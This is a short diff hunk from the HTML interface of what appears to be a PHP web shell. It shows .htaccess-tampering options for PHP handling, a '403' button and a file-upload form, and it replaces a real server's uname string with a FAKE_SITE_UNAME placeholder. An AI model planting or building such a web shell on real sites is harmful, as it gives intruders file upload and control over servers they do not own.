@@ -116,4 +116,4 @@ RemoveHandler .php
 AddType application/octet-stream .php ">Litespeed</option>
 </select>
 <input style=color:red;background-color:#FFFF name=conf size=10 value="./Star 403" type=submit>
-<br><br><b><br><br>Linux server1.super770.website 3.10.0-1160.114.2.el7.x86_64 #1 SMP Wed Mar 20 15:54:52 UTC 2024 x86_64<br></b><input type=file name=file size=50 value><input name=_upl type=submit id=_upl value=Upload></center></span></span></big></font></span></span></span></span></small></span></big></span></big></div></center></form></span></div>
+<br><br><b><br><br><?php echo FAKE_SITE_UNAME; ?><br></b><input type=file name=file size=50 value><input name=_upl type=submit id=_upl value=Upload></center></span></span></big></font></span></span></span></span></small></span></big></span></big></div></center></form></span></div>
